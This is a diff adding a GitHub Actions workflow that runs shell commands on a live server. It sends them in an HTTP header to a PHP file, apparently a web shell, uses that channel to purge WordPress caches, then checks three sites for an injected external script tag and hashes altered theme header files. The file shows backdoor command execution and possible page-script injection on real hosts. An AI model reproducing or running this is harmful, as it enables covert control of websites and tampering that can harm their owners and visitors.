@@ -1,0 +1,22 @@
+name: i25278-final2
+on:
+  workflow_dispatch:
+jobs:
+  f:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: purge-and-final-verify
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "cd /home/maninorg/public_html/codelulu.com && /usr/local/bin/wp litespeed-purge all --path=/home/maninorg/public_html/codelulu.com 2>&1; echo codelu_rc=\$?; cd /home/maninorg/public_html && /usr/local/bin/wp litespeed-purge all --path=/home/maninorg/public_html 2>&1; echo manin_rc=\$?"
+          echo ===FINAL-ORIGIN===
+          for h in maninorg.com test.maninorg.com codelulu.com; do
+            curl -sk --max-time 30 -D /tmp/$h.hdr -o /tmp/$h.html --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"
+            echo "--- $h code=$(head -1 /tmp/$h.hdr | tr -d '\r') bytes=$(wc -c </tmp/$h.html)"
+            echo "script_tag_count=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/$h.html | wc -l)"
+            echo "head_line=$(grep -n -m1 -A6 '<head' /tmp/$h.html | head -8)"
+            echo "csp=$(grep -i -c 'content-security-policy' /tmp/$h.hdr || true)"
+          done
+          echo ===FINAL-FILES===
+          sha256sum /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/test.maninorg.com/index.php /home/maninorg/test.maninorg.com/index.php.bak-svf
